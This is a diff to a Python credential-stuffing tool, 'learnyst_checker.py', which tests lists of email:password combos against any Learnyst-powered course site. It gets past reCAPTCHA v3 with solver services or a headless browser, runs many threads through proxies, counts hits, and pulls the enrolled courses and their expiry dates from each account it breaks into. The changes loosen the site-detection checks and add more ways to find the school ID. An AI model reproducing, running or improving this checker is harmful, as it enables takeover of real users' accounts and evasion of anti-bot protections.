@@ -2,24 +2,7 @@
 # -*- coding: utf-8 -*-
 """
 Learnyst universal account checker (Python 3, stdlib only — no pip deps).
-
-Works with ANY Learnyst-powered site (custom domains, subdomains, *.learnyst.com).
-Returns enrollment expiry dates when the site exposes them.
-
-Input format : email:password   (one combo per line)
-
-Examples:
-    python3 learnyst_checker.py -f combos.txt --site-url https://courses.algocamp.io
-    python3 learnyst_checker.py -f combos.txt --site-url https://academy.example.com
-    python3 learnyst_checker.py -f combos.txt --school-id 1234 --site-key 6L... --action validate_captcha
-    echo "user@gmail.com:pass123" | python3 learnyst_checker.py --site-url https://x.learnyst.com
-    python3 learnyst_checker.py --discover https://courses.algocamp.io
-
-reCAPTCHA v3 is required for login ("rtoken"). Auto-picked free solver:
-    Linux : apt install xvfb webkit2gtk-driver
-    any OS: pip install playwright && python3 -m playwright install chromium
-Or paid: --captcha-service capsolver --captcha-key KEY
-Or manual single-use token: --rtoken "03AFcWeA..."
+Works with ANY Learnyst-powered site. Returns enrollment expiry when available.
 """
 
 import argparse
@@ -39,8 +22,6 @@ import urllib.parse
 
 API = "https://apig.learnyst.com/learn"
 
-# Platform defaults (shared Learnyst widget key, used as fallback only
-# AFTER the Learnyst fingerprint gate passes).
 SITE_URL = "https://courses.algocamp.io/"
 SITE_KEY = "6LdfQaYpAAAAAGqdrV_3f_S2N08Vx8U82eavQHFj"
 SITE_ACTION = "validate_captcha"
@@ -72,69 +53,17 @@ def base_headers(origin=None, referer=None):
 
 LOGIN_QUERY = """mutation Login($input: LoginInput!) {
   login(input: $input) {
-    adminPermissionDetails
-    contentVersion
-    createdAt
-    customDomain
-    defaultCoursesEnrolled
-    dob
-    domain
-    email
-    emailReason
-    emailStatus
-    emailVerificationType
-    exchangeToken
-    id
-    isAffiliate
-    isAlreadyEnrolledToProduct
-    isDiscussionEnabled
-    isEmailConfirmed
-    isMobVerified
-    isMobileSubscribed
-    isNewSignup
-    isNewsletterSubscribed
-    isNotebookEnabled
-    isOtpVerified
-    isPirateUser
-    isScheduledTestEnabled
-    isValidEmail
-    leaderboard
-    lystDomain
-    mobile
-    name
-    otpRegion
-    pan
-    planActivatedAt
-    preferredLanguageId
-    profile
-    profileBuilderConfig
-    profilePhoto
-    redirectionUrl
-    schoolCdnPath
-    schoolCreatedAt
-    schoolCurrency
-    schoolFavIcon
-    schoolId
-    schoolLogo
-    schoolName
-    schoolTheme
-    schoolType
-    segment
-    segmentPath
-    serverTime
-    signInCount
-    signupState
-    signupType
-    skipCount
-    subscriptionId
-    token
-    userType
-    username
-    whiteLabled
-    wmarkMsg
-    wmarkStatus
-    consentDetails
-    __typename
+    adminPermissionDetails contentVersion createdAt customDomain defaultCoursesEnrolled
+    dob domain email emailReason emailStatus emailVerificationType exchangeToken id
+    isAffiliate isAlreadyEnrolledToProduct isDiscussionEnabled isEmailConfirmed
+    isMobVerified isMobileSubscribed isNewSignup isNewsletterSubscribed isNotebookEnabled
+    isOtpVerified isPirateUser isScheduledTestEnabled isValidEmail leaderboard lystDomain
+    mobile name otpRegion pan planActivatedAt preferredLanguageId profile
+    profileBuilderConfig profilePhoto redirectionUrl schoolCdnPath schoolCreatedAt
+    schoolCurrency schoolFavIcon schoolId schoolLogo schoolName schoolTheme schoolType
+    segment segmentPath serverTime signInCount signupState signupType skipCount
+    subscriptionId token userType username whiteLabled wmarkMsg wmarkStatus
+    consentDetails __typename
   }
 }"""
 
@@ -523,11 +452,9 @@ def do_login(email, password, school_id, rtoken, device_id, proxy, timeout, veri
 
 
 # ── expiry-aware enrollments ──────────────────────────────────────────────
-# Different Learnyst schools expose expiry under different GraphQL field
-# names. Probe once per school, cache the field that works.
 
 _expiry_lock = threading.Lock()
-_expiry_fields = {}   # school_id -> field name ("" = none found)
+_expiry_fields = {}
 _EXPIRY_CANDIDATES = [
     "expiryDate", "validUntil", "validTill", "expiresAt",
     "expiresOn", "endDate", "expiry",
@@ -582,7 +509,6 @@ def _resolve_expiry_field(token, school_id, proxy, timeout, verify, origin, refe
         low = err.lower()
         if "cannot query field" in low or "unknown field" in low or "unknown argument" in low:
             continue
-        # any other error — stop probing, assume no field
         chosen = ""
         break
     with _expiry_lock:
@@ -606,7 +532,6 @@ def do_enrollments(token, school_id, proxy, timeout, verify=True,
 
 def do_products(token, school_id, ids, proxy, timeout, verify=True,
                 origin=None, referer=None):
-    """Returns list of {'id': str, 'title': str}."""
     headers = base_headers(origin, referer)
     headers["authorization"] = "Bearer " + token
     payload = {
@@ -633,10 +558,6 @@ def do_products(token, school_id, ids, proxy, timeout, verify=True,
 
 def do_enrolled_courses_detailed(token, school_id, proxy, timeout, verify=True,
                                  origin=None, referer=None):
-    """
-    Returns list of:
-        {'productId': str, 'title': str, 'expiry': str|None}
-    """
     enrolls = do_enrollments(token, school_id, proxy, timeout, verify, origin, referer)
     product_ids = []
     for n in enrolls:
@@ -648,10 +569,7 @@ def do_enrolled_courses_detailed(token, school_id, proxy, timeout, verify=True,
     products = do_products(token, school_id, product_ids, proxy, timeout, verify,
                            origin, referer)
     id_to_title = {p["id"]: p["title"] for p in products}
-
-    # determine the active expiry field for this school
     field = _resolve_expiry_field(token, school_id, proxy, timeout, verify, origin, referer)
-
     out = []
     for n in enrolls:
         pid = str(n.get("productId") or "").strip()
@@ -660,7 +578,6 @@ def do_enrolled_courses_detailed(token, school_id, proxy, timeout, verify=True,
         if field and n.get(field):
             expiry = n.get(field)
         if expiry is None:
-            # some sites may return the field anyway; grab first known candidate
             for cand in _EXPIRY_CANDIDATES:
                 if n.get(cand):
                     expiry = n.get(cand)
@@ -672,7 +589,6 @@ def do_enrolled_courses_detailed(token, school_id, proxy, timeout, verify=True,
 
 def do_enrolled_courses(token, school_id, proxy, timeout, verify=True,
                         origin=None, referer=None):
-    """Legacy helper — returns (list-of-titles, enrolls)."""
     detailed = do_enrolled_courses_detailed(token, school_id, proxy, timeout,
                                             verify, origin, referer)
     titles = [d["title"] for d in detailed]
@@ -693,19 +609,20 @@ def parse_combo(line):
 
 
 # ---------------------------------------------------------------------------
-# UNIVERSAL site discovery — works on any Learnyst-powered site
+# UNIVERSAL site discovery
 # ---------------------------------------------------------------------------
 
 _RECAPTCHA_KEY_RE = re.compile(r'(?:render=|siteKey["\']?\s*[:=]\s*["\']?)(6L[A-Za-z0-9_-]{30,})')
 _SCHOOL_ID_PATTERNS = [
-    re.compile(r'schoolId["\']?\s*[:=]\s*["\']?(\d{3,})', re.I),
-    re.compile(r'"schoolId"\s*:\s*"?(\d+)"?', re.I),
-    re.compile(r'school_id["\']?\s*[:=]\s*["\']?(\d+)', re.I),
-    re.compile(r'data-school-id=["\'](\d+)', re.I),
+    re.compile(r'websites/(\d+)', re.I),
+    re.compile(r'schoolId["\']?\s*[:=]\s*["\']?(\d{2,})', re.I),
+    re.compile(r'"schoolId"\s*:\s*"?(\d{2,})"?', re.I),
+    re.compile(r'school_id["\']?\s*[:=]\s*["\']?(\d{2,})', re.I),
+    re.compile(r'data-school-id=["\'](\d{2,})', re.I),
+    re.compile(r'"schoolId"\s*:\s*(\d{2,})', re.I),
     re.compile(r'learnyst[^"\']{0,80}schoolId["\']?\s*[:=]\s*["\']?(\d+)', re.I),
 ]
 
-# fingerprints that only Learnyst sites carry
 _LEARNYST_MARKERS = (
     "apig.learnyst.com",
     "edge-cdn.learnyst.com",
@@ -715,42 +632,23 @@ _LEARNYST_MARKERS = (
     "listLearnerEnrollments",
     "learnyst-apps",
     "fast-checkout-wrapper",
+    "learnyst",
 )
 
 
 def _is_learnyst(text, url=""):
     blob = ((text or "") + " " + (url or "")).lower()
-    for m in _LEARNYST_MARKERS:
-        if m in blob:
-            return True
-    return False
+    return any(m in blob for m in _LEARNYST_MARKERS)
 
 
 def _extract_school_id(text):
-    """Extract schoolId from HTML/JS. Prefers websites/(\d+) path, ignores 0."""
     if not text:
         return None
-
-    # 1) primary: Learnyst resource path websites/{school_id}
-    m = re.search(r'websites/(\d+)', text, re.I)
-    if m:
-        sid = m.group(1)
-        if sid != "0":
-            return sid
-
-    # 2) fallback: schoolId fields
     for pat in _SCHOOL_ID_PATTERNS:
-        m = pat.search(text)
-        if m:
+        for m in pat.finditer(text):
             sid = m.group(1)
-            if sid and sid != "0":
+            if sid and sid != "0" and sid.lstrip("0"):
                 return sid
-
-    # 3) last resort: learnyst string followed by a number
-    m = re.search(r'learnyst[^"\']{0,80}schoolId["\']?\s*[:=]\s*["\']?(\d+)', text, re.I)
-    if m and m.group(1) != "0":
-        return m.group(1)
-
     return None
 
 
@@ -774,11 +672,35 @@ def _extract_action(text):
     return m.group(1) if m else None
 
 
+def _iter_next_data(html):
+    m = re.search(r'<script[^>]+id="__NEXT_DATA__"[^>]*>(.*?)</script>', html or "", re.S | re.I)
+    if m:
+        try:
+            return json.loads(m.group(1))
+        except Exception:
+            return None
+    return None
+
+
+def _deep_find_school_id(obj):
+    if isinstance(obj, dict):
+        for k, v in obj.items():
+            if k.lower() in ("schoolid", "school_id") and isinstance(v, (str, int)):
+                s = str(v)
+                if s and s != "0":
+                    return s
+            r = _deep_find_school_id(v)
+            if r:
+                return r
+    elif isinstance(obj, list):
+        for i in obj:
+            r = _deep_find_school_id(i)
+            if r:
+                return r
+    return None
+
+
 def discover_site(url, timeout=30, verify=True):
-    """
-    Auto-detect schoolId + reCAPTCHA site key/action for ANY Learnyst site.
-    REJECTS non-Learnyst URLs (returns {'error': 'not a Learnyst site ...'}).
-    """
     base = url.rstrip("/")
     school_id = site_key = action = version = None
     htmls = []
@@ -793,6 +715,10 @@ def discover_site(url, timeout=30, verify=True):
             learnyst_seen = True
         if not school_id:
             school_id = _extract_school_id(html)
+        if not school_id:
+            nd = _iter_next_data(html)
+            if nd:
+                school_id = _deep_find_school_id(nd)
         if not site_key:
             site_key = _extract_site_key(html)
         if not action:
@@ -807,8 +733,11 @@ def discover_site(url, timeout=30, verify=True):
         return {"error": "could not fetch any login/home page for %s" % base}
 
     script_srcs = []
+    inline_scripts = []
     for html in htmls:
         script_srcs += re.findall(r'<script[^>]+src=["\']([^"\']+)["\']', html)
+        inline_scripts += re.findall(r'<script(?![^>]*src=)[^>]*>(.*?)</script>', html, re.S | re.I)
+
     if version:
         script_srcs.insert(
             0,
@@ -816,11 +745,26 @@ def discover_site(url, timeout=30, verify=True):
             "next-js/v%s/widgets/assets/fast-checkout-wrapper.js" % version,
         )
 
+    for js in inline_scripts:
+        if _is_learnyst(js, base):
+            learnyst_seen = True
+        if not school_id:
+            school_id = _extract_school_id(js)
+        if not site_key:
+            site_key = _extract_site_key(js)
+        if not action:
+            action = _extract_action(js)
+        if school_id and site_key and action:
+            break
+
     seen = set()
+    fetched = 0
     for src in script_srcs:
         if not src or src in seen:
             continue
         seen.add(src)
+        if fetched >= 15:
+            break
         if src.startswith("//"):
             src = "https:" + src
         elif src.startswith("/"):
@@ -830,6 +774,7 @@ def discover_site(url, timeout=30, verify=True):
         if "google.com/recaptcha" in src:
             continue
         st, js = http_get(src, timeout=timeout, verify=verify)
+        fetched += 1
         if not st or not js:
             continue
         if _is_learnyst(js, src):
@@ -840,16 +785,12 @@ def discover_site(url, timeout=30, verify=True):
             action = _extract_action(js)
         if not school_id:
             school_id = _extract_school_id(js)
-        if school_id and site_key and action and learnyst_seen:
+        if school_id and site_key and action:
             break
 
-    # ── HARD REJECT: not a Learnyst platform ──────────────────────────────
     if not learnyst_seen and not school_id:
         return {"error": "not a Learnyst site (no Learnyst fingerprint or schoolId found)"}
-    if not school_id:
-        return {"error": "Learnyst fingerprint seen but schoolId not found (login page may be gated)"}
 
-    # only now apply platform fallbacks
     if not site_key:
         site_key = SITE_KEY
     if not action:
@@ -873,22 +814,21 @@ def main():
     ap = argparse.ArgumentParser(description="Learnyst universal email:pass checker")
     ap.add_argument("combos", nargs="*", help="email:password pairs passed directly")
     ap.add_argument("-f", "--file", help="file with email:password combos")
-    ap.add_argument("--school-id", default=None, help="school id (auto-detected if --site-url given)")
-    ap.add_argument("--ids", default="all", help="comma separated product ids; default 'all' = all enrolled")
-    ap.add_argument("--rtoken", default=None, help="fixed rtoken; 'empty' = send empty string")
-    ap.add_argument("--rtoken-len", type=int, default=2000, help="dummy rtoken length")
+    ap.add_argument("--school-id", default=None, help="school id")
+    ap.add_argument("--ids", default="all", help="comma separated product ids")
+    ap.add_argument("--rtoken", default=None, help="fixed rtoken; 'empty' = empty")
+    ap.add_argument("--rtoken-len", type=int, default=2000)
     ap.add_argument("--captcha-service",
                     choices=["capsolver", "twocaptcha", "browser", "webkit"], default=None)
-    ap.add_argument("--captcha-key", default=None, help="solver API key")
+    ap.add_argument("--captcha-key", default=None)
     ap.add_argument("--browser-headful", action="store_true")
     ap.add_argument("--captcha-timeout", type=int, default=180)
-    ap.add_argument("--site-url", default=None, help="any Learnyst site URL (default %s)" % SITE_URL)
-    ap.add_argument("--site-key", default=None, help="reCAPTCHA v3 site key (auto-detected if omitted)")
-    ap.add_argument("--action", default=None, help="reCAPTCHA v3 action (auto-detected if omitted)")
+    ap.add_argument("--site-url", default=None)
+    ap.add_argument("--site-key", default=None)
+    ap.add_argument("--action", default=None)
     ap.add_argument("--origin", default=None)
     ap.add_argument("--referer", default=None)
-    ap.add_argument("--discover", default=None, metavar="URL",
-                    help="auto-detect school-id + site-key for a Learnyst site, then exit")
+    ap.add_argument("--discover", default=None, metavar="URL")
     ap.add_argument("-t", "--threads", type=int, default=5)
     ap.add_argument("--proxy", default=None)
     ap.add_argument("--timeout", type=int, default=30)
@@ -906,15 +846,6 @@ def main():
         print("  widget ver: %s" % (info.get("version") or "unknown"))
         print("  site-key  : %s" % (info.get("site_key") or "NOT FOUND"))
         print("  action    : %s" % info.get("action"))
-        print()
-        cmd = "python3 learnyst_checker.py -f combos.txt"
-        if info.get("school_id"):
-            cmd += " --school-id %s" % info["school_id"]
-        cmd += " --site-url %s/" % info["url"]
-        if info.get("site_key"):
-            cmd += " --site-key %s" % info["site_key"]
-        cmd += " --captcha-service browser"
-        print("Command:\n  %s" % cmd)
         sys.exit(0)
 
     _site = (args.site_url or SITE_URL).rstrip("/")
@@ -929,7 +860,6 @@ def main():
             if part.isdigit():
                 ids.append(int(part))
 
-    # rtoken mode
     rtoken_mode = "auto"
     fixed_rtoken = None
     if args.captcha_service:
@@ -954,31 +884,23 @@ def main():
             except ImportError:
                 rtoken_mode = None
         if rtoken_mode is None:
-            sys.stderr.write(
-                "free captcha needs one of:\n"
-                "  Linux : apt install xvfb webkit2gtk-driver\n"
-                "  any OS: pip install playwright && python3 -m playwright install chromium\n"
-                "or paid : --captcha-service capsolver --captcha-key KEY\n")
+            sys.stderr.write("free captcha needs playwright or webkit\n")
             sys.exit(1)
 
     if rtoken_mode == "browser":
         try:
             import playwright  # noqa: F401
         except ImportError:
-            sys.stderr.write("browser mode needs playwright.\n"
-                             "Install: pip install playwright && python3 -m playwright install chromium\n")
+            sys.stderr.write("browser mode needs playwright\n")
             sys.exit(1)
     if rtoken_mode == "webkit":
         import shutil
         if not (shutil.which("Xvfb") and shutil.which("WebKitWebDriver")):
-            sys.stderr.write("webkit mode needs Xvfb + WebKitWebDriver.\n"
-                             "Install: apt install xvfb webkit2gtk-driver\n")
+            sys.stderr.write("webkit mode needs Xvfb + WebKitWebDriver\n")
             sys.exit(1)
     if rtoken_mode in ("browser", "webkit") and args.threads > 1:
-        print("NOTE: %s mode forces threads=1" % rtoken_mode)
         args.threads = 1
 
-    # discovery if needed
     need_discover = args.school_id is None or (
         rtoken_mode in ("capsolver", "twocaptcha", "browser", "webkit")
         and (args.site_key is None or args.action is None)
@@ -987,7 +909,7 @@ def main():
         info = discover_site(_site, args.timeout, args.verify)
         if info.get("error"):
             if args.school_id is None:
-                sys.stderr.write("auto-discover failed: %s\npass --school-id manually\n" % info["error"])
+                sys.stderr.write("auto-discover failed: %s\n" % info["error"])
                 sys.exit(1)
         else:
             if args.school_id is None and info.get("school_id"):
@@ -998,11 +920,11 @@ def main():
                 args.action = info["action"]
 
     if not args.school_id:
-        sys.stderr.write("error: school-id missing; pass --school-id\n")
+        sys.stderr.write("error: school-id missing\n")
         sys.exit(1)
     if rtoken_mode in ("capsolver", "twocaptcha", "browser", "webkit"):
         if not args.site_key:
-            sys.stderr.write("error: site-key missing; pass --site-key\n")
+            sys.stderr.write("error: site-key missing\n")
             sys.exit(1)
         args.action = args.action or SITE_ACTION
 
@@ -1033,10 +955,8 @@ def main():
         ap.print_help()
         sys.exit(1)
 
-    print("Loaded %d combo(s) | school=%s | ids=%s | rtoken=%s | threads=%d | site=%s"
-          % (len(combos), args.school_id, (ids if ids else "all(enrolled)"),
-             rtoken_mode, args.threads, _site))
-    print("-" * 80)
+    print("Loaded %d combo(s) | school=%s | threads=%d | site=%s"
+          % (len(combos), args.school_id, args.threads, _site))
 
     q = queue.Queue()
     for c in combos:
@@ -1147,7 +1067,6 @@ def main():
     for t in threads:
         t.join()
 
-    print("-" * 80)
     print("Done. HIT=%d  BAD=%d" % (stats["hit"], stats["bad"]))
 
 
